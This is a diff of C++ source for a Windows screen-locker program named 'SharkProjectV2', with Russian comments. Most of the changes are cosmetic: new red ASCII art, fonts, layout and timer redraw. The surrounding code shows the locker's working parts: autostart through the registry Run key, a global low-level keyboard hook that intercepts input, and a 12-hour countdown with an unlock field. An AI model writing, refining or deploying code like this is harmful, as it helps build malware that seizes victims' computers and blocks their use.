@@ -1,3 +1,4 @@
+cpp
 #include <windows.h>
 #include <string>
 #include <cwchar>
@@ -6,7 +7,7 @@
 
 #pragma comment(lib, "advapi32.lib")
 
-HWND hMainWnd, hEdit, hTimerLabel, hBtn, hText1, hText2, hText3;
+HWND hMainWnd, hEdit, hTimerLabel, hBtn, hText1, hText2;
 int secondsLeft = 43200; // 12 часов
 bool unlocked = false;
 bool showIntro = true;
@@ -17,25 +18,44 @@ HHOOK hKeyboardHook;
 const wchar_t* regPath = L"Software\\Microsoft\\Windows\\CurrentVersion\\Run";
 const wchar_t* appName = L"SharkProjectV2";
 
-// Череп (заменен на стандартные символы, чтобы Consolas его отрисовал)
+// Твой новый арт
 const wchar_t* asciiArt[] = {
-L"          .-.",
-L"         |_:_|",
-L"        /(_Y_)\\",
-L"       ( \\/ \\/ )",
-L"        \\  ^  /",
-L"         |'-'|",
-L"         |   |",
-L"         |   |",
-L"         |   |",
-L"         |___|",
-L"        /     \\",
-L"       /       \\",
-L"      /         \\",
-L"     /           \\"
+L"▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒▒▒▒▒▒▒▒▒▒██████████████████████",
+L"▒▒▒▒▒▒▒▒▒▒█████▒▒▒═════════════════██",
+L"▒▒▒▒▒▒▒▒██▒═══════▒▒▒▒══════▒▒▒═════██",
+L"▒▒▒▒▒▒██══════▒▒═════════▒▒▒▒▒▒▒▒════█▒",
+L"▒▒▒▒▒▒█════▒▒═══▒═════▒▒══════▒▒▒▒═══▒█",
+L"▒▒▒▒▒█▒═══▒═════▒═════▒═════════▒═════█▒",
+L"▒▒▒▒▒█══════════════════▒████▒════════▒█",
+L"▒▒▒▒██═════████▒══════▒██═█████▒═══════██",
+L"▒▒▒██═▒═▒═███████═▒═══█══▒██████▒▒▒════▒██",
+L"▒▒▒█═▒════════▒▒██▒═══███▒══▒═════▒███▒══▒█",
+L"▒▒█▒══▒██▒══════▒▒═════▒════██══▒██▒══██══▒█",
+L"▒▒█▒══▒▒▒████═══█▒═══════════▒██▒═══█══█▒══█",
+L"▒▒█▒════▒═▒▒═══██═════▒█▒═════════███▒══█══█▒",
+L"▒▒▒█═▒══█════▒██══════▒▒█▒═════▒██▒═███▒█══█▒",
+L"▒▒▒█▒══██═══▒▒██════███═█═══▒███▒═══█══█═══█▒",
+L"▒▒▒██══███▒═════██▒═════▒▒███▒═█══▒██═════█▒▒",
+L"▒▒▒▒█══██▒███▒═══█═══▒████▒════█████═════██▒▒",
+L"▒▒▒▒█══█═▒══█████████▒▒══█══▒███▒═█═════██▒▒▒",
+L"▒▒▒▒█▒═███══▒═══█═══▒════█████▒█═██════██▒▒▒▒",
+L"▒▒▒▒█▒═███████▒██▒▒██▒█████▒═══▒██═════█▒▒▒▒▒",
+L"▒▒▒▒█▒═█████████████████▒═█════██═════██▒▒▒▒▒",
+L"▒▒▒▒█▒═████████████▒█▒════█══▒██══════█▒▒▒▒▒▒",
+L"▒▒▒▒█══▒██═█═█══█═══▒▒════▒███══════▒█▒▒▒▒▒▒▒",
+L"▒▒▒▒█═══██▒█═▒▒═▒▒══▒█══▒███▒═══▒▒═▒█▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█═════███████████████▒═══▒▒▒▒▒██▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█══════════▒▒▒▒▒═══════▒▒▒═▒██▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█═▒══▒▒════════════▒▒▒▒══▒██▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█══▒▒══▒════════▒▒▒▒═══▒██▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒█═══▒▒▒▒═════════════▒██▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒██═══════════════▒▒███▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒██══════════▒█████▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒▒▒███████████▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒",
+L"▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒▒"
 };
 
-// Перехват клавиш
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (nCode == HC_ACTION) {
         KBDLLHOOKSTRUCT* pKey = (KBDLLHOOKSTRUCT*)lParam;
@@ -104,12 +124,14 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         hBtn = CreateWindowW(L"BUTTON", L"Разблокировать", WS_CHILD | BS_PUSHBUTTON, 0, 0, 0, 0, hwnd, (HMENU)1, NULL, NULL);
 
         HFONT hFontBig = CreateFontW(36, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
-        HFONT hFontMid = CreateFontW(20, 0, 0, 0, FW_NORMAL, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
         HFONT hFontSmall = CreateFontW(18, 0, 0, 0, FW_NORMAL, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Segoe UI");
 
         SendMessage(hText1, WM_SETFONT, (WPARAM)hFontBig, TRUE);
         SendMessage(hText2, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
-        SendMessage(hTimerLabel, WM_SETFONT, (WPARAM)hFontMid, TRUE);
+        
+        HFONT hFontTimer = CreateFontW(26, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, FIXED_PITCH | FF_DONTCARE, L"Consolas");
+        SendMessage(hTimerLabel, WM_SETFONT, (WPARAM)hFontTimer, TRUE);
+        
         SendMessage(hEdit, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
         SendMessage(hBtn, WM_SETFONT, (WPARAM)hFontSmall, TRUE);
         
@@ -118,31 +140,32 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
         hKeyboardHook = SetWindowsHookExW(WH_KEYBOARD_LL, LowLevelKeyboardProc, GetModuleHandle(NULL), 0);
 
         SetTimer(hwnd, 1, 1000, NULL); 
-        SetTimer(hwnd, 3, 200, NULL); 
+        SetTimer(hwnd, 3, 50, NULL); // Быстрый вывод для широких символов
         break;
     }
     case WM_SIZE: {
         int w = LOWORD(lParam), h = HIWORD(lParam);
         
-        // Центрируем текст, чтобы ничего не налезало
-        SetWindowPos(hText1, NULL, w/2 - 400, h/2 - 150, 800, 60, SWP_NOZORDER);
-        SetWindowPos(hText2, NULL, w/2 - 450, h/2 - 70, 900, 80, SWP_NOZORDER);
-        SetWindowPos(hTimerLabel, NULL, w/2 - 150, h/2 + 30, 300, 30, SWP_NOZORDER);
-        SetWindowPos(hEdit, NULL, w/2 - 200, h/2 + 80, 400, 40, SWP_NOZORDER);
-        SetWindowPos(hBtn, NULL, w/2 - 120, h/2 + 140, 240, 45, SWP_NOZORDER);
+        SetWindowPos(hText1, NULL, w/2 - 400, h/2 - 180, 800, 60, SWP_NOZORDER);
+        SetWindowPos(hText2, NULL, w/2 - 450, h/2 - 100, 900, 80, SWP_NOZORDER);
+        SetWindowPos(hTimerLabel, NULL, w/2 - 200, h/2 - 10, 400, 40, SWP_NOZORDER);
+        SetWindowPos(hEdit, NULL, w/2 - 200, h/2 + 50, 400, 40, SWP_NOZORDER);
+        SetWindowPos(hBtn, NULL, w/2 - 120, h/2 + 110, 240, 45, SWP_NOZORDER);
         break;
     }
     case WM_TIMER: {
-        if (wParam == 1 && secondsLeft > 0 && !showIntro) {
-            secondsLeft--;
-            int h = secondsLeft / 3600, m = (secondsLeft % 3600) / 60, s = secondsLeft % 60;
-            wchar_t buf[64];
-            swprintf_s(buf, 64, L"Осталось: %02d:%02d:%02d", h, m, s);
-            SetWindowTextW(hTimerLabel, buf);
+        if (wParam == 1 && !showIntro) {
+            if (secondsLeft > 0) {
+                secondsLeft--;
+                int h = secondsLeft / 3600, m = (secondsLeft % 3600) / 60, s = secondsLeft % 60;
+                wchar_t buf[64];
+                swprintf_s(buf, 64, L"Осталось: %02d:%02d:%02d", h, m, s);
+                SetWindowTextW(hTimerLabel, buf);
+            }
         }
         if (wParam == 3 && showIntro) {
             introStep++;
-            if (introStep >= 14) { // Количество строк арта
+            if (introStep >= 33) { // 33 строки
                 KillTimer(hwnd, 3);
                 showIntro = false;
                 ShowWindow(hText1, SW_SHOW);
@@ -173,21 +196,19 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
             SetTextColor(hdc, RGB(255, 0, 0));
             SetBkMode(hdc, TRANSPARENT);
             
-            // Шрифт моноширинный (Consolas) для ровного вывода
-            HFONT hFontArt = CreateFontW(18, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, FIXED_PITCH | FF_DONTCARE, L"Consolas");
+            // Используем Consolas, чтобы символы были ровными
+            HFONT hFontArt = CreateFontW(16, 0, 0, 0, FW_NORMAL, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, FIXED_PITCH | FF_DONTCARE, L"Consolas");
             SelectObject(hdc, hFontArt);
             
-            // Центрируем арт
-            int startY = rect.bottom / 2 - (14 * 20) / 2;
+            int startY = rect.bottom / 2 - (33 * 18) / 2;
             for (int i = 0; i <= introStep; i++) {
-                if (i < 14) {
-                    RECT textRect = { 0, startY + (i * 20), rect.right, startY + (i * 20) + 20 };
+                if (i < 33) {
+                    RECT textRect = { 0, startY + (i * 18), rect.right, startY + (i * 18) + 18 };
                     DrawTextW(hdc, asciiArt[i], -1, &textRect, DT_CENTER | DT_TOP | DT_SINGLELINE);
                 }
             }
             DeleteObject(hFontArt);
             
-            // Текст загрузки
             SetTextColor(hdc, RGB(255, 255, 255));
             HFONT hFontIntro = CreateFontW(20, 0, 0, 0, FW_BOLD, FALSE, FALSE, FALSE, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, CLIP_DEFAULT_PRECIS, CLEARTYPE_QUALITY, DEFAULT_PITCH | FF_DONTCARE, L"Consolas");
             SelectObject(hdc, hFontIntro);
